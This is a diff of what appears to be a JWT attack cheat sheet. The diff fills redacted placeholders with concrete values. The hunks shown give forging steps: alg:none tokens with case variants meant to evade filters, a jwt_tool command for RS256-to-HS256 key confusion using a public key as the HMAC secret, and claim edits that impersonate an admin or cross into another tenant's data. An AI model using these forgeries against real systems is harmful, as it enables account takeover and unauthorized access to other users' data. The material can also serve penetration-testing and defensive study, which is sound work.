@@ -45,7 +45,7 @@ of **PyJWT**. Each forge below is the concept plus the claim to edit.
 **alg:none — become admin / another user**
 ```
 header:    {"alg":"none","typ":"JWT"}
-payload:   {"data":{"id":1,"email":"<EMAIL-REDACTED>","role":"admin"}}
+payload:   {"data":{"id":1,"email":"admin@target.example","role":"admin"}}
 signature: (empty — keep the trailing dot:  header.payload. )
 ```
 Some verifiers reject lowercase `none` but accept `None`/`NONE`/`nOnE` — try case variants.
@@ -56,7 +56,7 @@ Some verifiers reject lowercase `none` but accept `None`/`NONE`/`nOnE` — try c
    /.well-known/jwks.json (convert the JWK to PEM), a public-key file in the JS
    bundle, or recover it from two captured tokens (e.g. jwt_tool / rsa_sign2n).
 2. Re-sign an EDITED payload with HS256, using that PEM as the HMAC secret:
-      <REDACTED> <token> -X k -pk public.pem
+      jwt_tool <token> -X k -pk public.pem
    payload edit:  {"sub":"administrator"}   (or role:"admin" / another user's id)
 ```
 
@@ -100,7 +100,7 @@ bypasses time-based validation when the verifier does not enforce strict expiry 
 ```
 Identify tenant-related claims in a decoded real token: "org_id", "tenant", "account_id",
 "workspace_id", "customer_id". Edit the target claim to another tenant's value.
-Example: {"sub":"<EMAIL-REDACTED>","org_id":1234} → change org_id to an admin's org (e.g. 9999).
+Example: {"sub":"victim@org.com","org_id":1234} → change org_id to an admin's org (e.g. 9999).
 ```
 This is systematic IDOR via claims — if authorization logic trusts the token claims
 without checking ownership server-side, you cross into another tenant's resources.
